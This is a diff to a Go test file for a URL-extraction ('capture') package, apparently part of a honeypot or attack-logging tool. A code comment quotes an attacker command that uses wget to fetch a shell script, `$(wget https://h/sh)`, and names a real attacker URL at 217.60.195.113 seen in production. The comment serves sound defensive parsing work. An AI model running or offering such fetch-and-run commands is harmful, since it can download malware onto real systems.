@@ -3,7 +3,7 @@ package capture
 import "testing"
 
 // A command substitution wraps the URL in parens: `$(wget https://h/sh)`.
-// reHTTP's character class admits ')', so the captured token kept it and we
+// The old token pattern admitted ')', so the captured token kept it and we
 // recorded a second, unfetchable artifact row next to the real URL (observed on
 // prod: both `https://217.60.195.113/sh` and `https://217.60.195.113/sh)`).
 func TestExtractURLsDropsUnbalancedTrailingParen(t *testing.T) {
